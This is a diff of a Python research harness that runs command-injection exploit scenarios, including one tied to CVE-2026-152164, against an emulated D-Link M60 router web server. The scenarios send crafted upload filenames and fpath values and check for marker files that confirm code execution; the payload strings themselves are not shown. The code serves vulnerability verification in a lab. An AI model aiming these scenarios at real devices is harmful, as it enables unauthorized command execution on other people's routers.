@@ -1,14 +1,14 @@
-"""Harness-assisted live scenarios for D-Link M60 A1 1.20.B02.
+"""Harness-assisted / stock-state live scenarios for D-Link M60 A1 1.20.B02.
 
-The M60 qemu image has no /dev/mtd2, so csman's mode field (key 66433) is
-empty and the DHMAPI Login action returns
-"[Login] is not required in current mode[] for this model".
+The stock emulation state is restored from /boot/www.tgz: extract the web
+root and copy reset.dat, pre4.dat and pre7.dat into /tmp/csman.  With that
+state csman has a real WirelessRouter mode and no memory patch is needed.
 
-This adapter is deliberately firmware-scoped and test-harness-only:
+This adapter is deliberately firmware-scoped:
 
 * it starts csmanuds and httpd inside a chroot+qemu-aarch64 session;
-* it patches sub_3EE50 in the running qemu process to make the mode parser
-  return WirelessRouter(64), so the normal DHMAPI Login challenge runs;
+* an optional, explicitly flagged mode harness patches sub_3EE50 to make the
+  mode parser return WirelessRouter(64) when /dev/mtd2 is absent;
 * it obtains a pre-login uid Cookie and sends the verified M60 payloads.
 
 Run inside a user+network namespace with br0 192.168.0.1 already configured,
@@ -20,9 +20,9 @@ for example::
       python -m mango.dynamic.m60_scenarios --binary .../usr/bin/httpd \
         --rootfs /home/vboxuser/m60-rootfs-extract'
 
-This is not a generic trigger recipe, a stock exploit proof, or an entry in
-the Study keep verdict path.  The in-memory patch is recorded with its
-guest address and before/after bytes in every result.
+This is not a generic trigger recipe or an entry in the Study keep verdict
+path.  Any in-memory patch is recorded with its guest address and
+before/after bytes in every result.
 """
 from __future__ import annotations
 
@@ -32,7 +32,9 @@ import hmac
 import json
 import os
 import re
+import shutil
 import subprocess
+import tarfile
 import time
 import urllib.parse
 from pathlib import Path
@@ -147,6 +149,37 @@ def _runtime(rootfs: Path) -> dict:
             "cwd": "/"}
 
 
+def prepare_csman_runtime(rootfs) -> dict:
+    """Restore the stock /tmp/www3 webroot and /tmp/csman reset data.
+
+    The public M60 advisory says to extract /boot/www.tgz to the web root and
+    copy reset.dat, pre4.dat, pre7.dat into /tmp/csman.  With this stock
+    state csman has a real WirelessRouter mode and no memory patch is needed.
+    """
+    root = Path(rootfs).resolve()
+    archive = root / "boot" / "www.tgz"
+    webroot = root / "tmp" / "www3"
+    csman = root / "tmp" / "csman"
+    if not archive.is_file():
+        raise RuntimeError(f"missing M60 web archive: {archive}")
+    webroot.mkdir(parents=True, exist_ok=True)
+    csman.mkdir(parents=True, exist_ok=True)
+    with tarfile.open(archive, "r:gz") as bundle:
+        for member in bundle.getmembers():
+            if member.name.startswith("/") or ".." in Path(member.name).parts:
+                raise RuntimeError(f"unsafe member in M60 www.tgz: {member.name}")
+        bundle.extractall(webroot)
+    copied = []
+    for name in ("reset.dat", "pre4.dat", "pre7.dat"):
+        source = webroot / name
+        if not source.is_file():
+            raise RuntimeError(f"missing M60 csman data file: {name}")
+        shutil.copyfile(source, csman / name)
+        copied.append(name)
+    return {"kind": "m60_stock_csman_runtime", "webroot": str(webroot),
+            "csman_files": copied}
+
+
 def _wait_file(path: Path, timeout: float) -> bool:
     deadline = time.time() + timeout
     while time.time() < deadline:
@@ -157,19 +190,22 @@ def _wait_file(path: Path, timeout: float) -> bool:
 
 
 class M60HarnessSession:
-    """Start one fresh M60 httpd and apply the explicit mode harness."""
+    """Start one fresh M60 httpd with stock csman state (or explicit harness)."""
 
     def __init__(self, rootfs, *, host="192.168.0.1", port=80,
-                 timeout=8.0, ready_timeout=15.0, log=print):
+                 timeout=8.0, ready_timeout=15.0, log=print,
+                 mode_harness=False):
         self.root = Path(rootfs).resolve()
         self.host = host
         self.port = port
         self.timeout = timeout
         self.ready_timeout = ready_timeout
         self.log = log
+        self.mode_harness = mode_harness
         self.session = None
         self.csman = None
         self.patches = []
+        self.runtime_state = None
 
     def __enter__(self):
         self.start()
@@ -181,6 +217,7 @@ class M60HarnessSession:
 
     def start(self):
         runtime = _runtime(self.root)
+        self.runtime_state = prepare_csman_runtime(self.root)
         for stale in (self.root / "tmp" / "csman" / "s",
                       self.root / "tmp" / "csman" / "socket_type",
                       self.root / "var" / "run" / "csman.pid"):
@@ -202,14 +239,17 @@ class M60HarnessSession:
         if not self.session.start():
             self.stop()
             raise RuntimeError(self.session.error or "M60 httpd did not listen")
-        time.sleep(0.3)
-        pids = _find_qemu_httpd_pids()
-        if not pids:
-            self.stop()
-            raise RuntimeError("M60 qemu httpd pid not found")
-        self.patches = [patch_mode(pid) for pid in pids]
-        time.sleep(0.2)
-        self.log(f"    [m60-harness] mode patched in pid(s) {pids} (harness-assisted)")
+        if self.mode_harness:
+            time.sleep(0.3)
+            pids = _find_qemu_httpd_pids()
+            if not pids:
+                self.stop()
+                raise RuntimeError("M60 qemu httpd pid not found")
+            self.patches = [patch_mode(pid) for pid in pids]
+            time.sleep(0.2)
+            self.log(f"    [m60-harness] mode patched in pid(s) {pids} (harness-assisted)")
+        else:
+            self.log("    [m60] stock csman state restored; no memory patch used")
         return self
 
     def stop(self):
@@ -273,12 +313,18 @@ def _without_login_auth(action: str, timestamp: str | None = None) -> str:
     return f"{digest} {ts}"
 
 
+def _marker_paths(root: Path, name: str) -> list[Path]:
+    """The M60 shell cwd moves to /tmp/www3 after the webroot is restored."""
+    return [root / name, root / "tmp" / "www3" / name]
+
+
 def _scenario_flupl_restore(session: M60HarnessSession, cookie: str) -> dict:
-    marker = session.root / "x"
-    try:
-        marker.unlink()
-    except OSError:
-        pass
+    markers = _marker_paths(session.root, "x")
+    for marker in markers:
+        try:
+            marker.unlink()
+        except OSError:
+            pass
     boundary = "----m60boundary"
     body = (
         f"--{boundary}\r\n"
@@ -298,21 +344,23 @@ def _scenario_flupl_restore(session: M60HarnessSession, cookie: str) -> dict:
         },
         "body": body,
     })
-    hit = marker.is_file()
+    hit_path = next((path for path in markers if path.is_file()), None)
+    hit = hit_path is not None
     return {"scenario": "cve-2026-152164-flupl-restore",
             "cve": "CVE-2026-152164",
             "status": "exec-confirmed" if hit else "no-crash",
-            "marker_hit": hit, "marker": str(marker), "passed": hit,
+            "marker_hit": hit, "marker": str(hit_path or markers[0]), "passed": hit,
             "http": (result.get("resp") or "").splitlines()[:1],
             "value": FLUPL_RESTORE_FILENAME}
 
 
 def _scenario_self_fpath(session: M60HarnessSession, cookie: str) -> dict:
-    marker = session.root / "m60_self_pwn"
-    try:
-        marker.unlink()
-    except OSError:
-        pass
+    markers = _marker_paths(session.root, "m60_self_pwn")
+    for marker in markers:
+        try:
+            marker.unlink()
+        except OSError:
+            pass
     query = urllib.parse.urlencode({
         "rd": "/", "query_type": "edit",
         "fpath": FLUPL_SELF_FILENAME, "fcontent": "x",
@@ -328,10 +376,11 @@ def _scenario_self_fpath(session: M60HarnessSession, cookie: str) -> dict:
         },
         "body": "",
     })
-    hit = marker.is_file()
+    hit_path = next((path for path in markers if path.is_file()), None)
+    hit = hit_path is not None
     return {"scenario": "sub_367A0-flupl-self-fpath",
             "function": "sub_367A0", "status": "exec-confirmed" if hit else "no-crash",
-            "marker_hit": hit, "marker": str(marker), "passed": hit,
+            "marker_hit": hit, "marker": str(hit_path or markers[0]), "passed": hit,
             "http": (result.get("resp") or "").splitlines()[:1],
             "value": FLUPL_SELF_FILENAME}
 
@@ -345,37 +394,42 @@ SCENARIOS = {
 
 
 def run_scenario(name, *, binary, rootfs, host="192.168.0.1", port=80,
-                 timeout=8.0, log=print):
+                 timeout=8.0, log=print, mode_harness=False):
     """Run one reviewed M60 live scenario with a fresh harnessed service."""
     if name not in SCENARIOS:
         raise KeyError(name)
     actual_sha = _verify_binary(binary)
     spec = SCENARIOS[name]
     with M60HarnessSession(rootfs, host=host, port=port, timeout=timeout,
-                           log=log) as session:
+                           log=log, mode_harness=mode_harness) as session:
         cookie = session.login_cookie()
         result = spec["run"](session, cookie)
         result["function"] = spec["function"]
         result["harness"] = session.patches
+        result["runtime_state"] = session.runtime_state
         result["auth"] = {"kind": "dhmapi_login_request_cookie_uid",
                           "cookie_len": len(cookie),
-                          "harness_assisted": True}
+                          "harness_assisted": bool(session.patches)}
         result["binary_sha256"] = actual_sha
         result["target"] = TARGET
         return result
 
 
-def run_all(*, binary, rootfs, host="192.168.0.1", port=80, timeout=8.0, log=print):
+def run_all(*, binary, rootfs, host="192.168.0.1", port=80, timeout=8.0,
+            log=print, mode_harness=False):
     results = {}
     for name in SCENARIOS:
         log(f"[m60-scenario] {name}")
         results[name] = run_scenario(
             name, binary=binary, rootfs=rootfs, host=host, port=port,
-            timeout=timeout, log=log)
+            timeout=timeout, log=log, mode_harness=mode_harness)
+    harness_used = any(item.get("harness") for item in results.values())
     return {"schema": "mango-m60-live-scenarios/1",
             "target": TARGET, "binary_sha256": BINARY_SHA256,
-            "harness_note": "sub_3EE50 mode patch and pre-login uid session "
-                            "are harness-assisted; this is not a stock exploit proof.",
+            "harness_note": (
+                "sub_3EE50 mode patch was explicitly enabled; harness-assisted."
+                if harness_used else
+                "stock csman state restored from www.tgz; no memory patch used"),
             "all_passed": all(item.get("passed") for item in results.values()),
             "scenarios": results}
 
@@ -388,14 +442,19 @@ def main(argv=None):
     parser.add_argument("--port", type=int, default=80)
     parser.add_argument("--timeout", type=float, default=8.0)
     parser.add_argument("--scenario", choices=[*SCENARIOS, "all"], default="all")
+    parser.add_argument("--mode-harness", action="store_true",
+                        help="explicitly patch sub_3EE50 mode (fallback when "
+                             "stock csman data is unavailable)")
     args = parser.parse_args(argv)
     if args.scenario == "all":
         result = run_all(binary=args.binary, rootfs=args.rootfs,
-                         host=args.host, port=args.port, timeout=args.timeout)
+                         host=args.host, port=args.port, timeout=args.timeout,
+                         mode_harness=args.mode_harness)
     else:
         result = run_scenario(args.scenario, binary=args.binary,
                               rootfs=args.rootfs, host=args.host,
-                              port=args.port, timeout=args.timeout)
+                              port=args.port, timeout=args.timeout,
+                              mode_harness=args.mode_harness)
     print(json.dumps(result, ensure_ascii=False, indent=2))
     if args.scenario == "all":
         return 0 if result["all_passed"] else 1
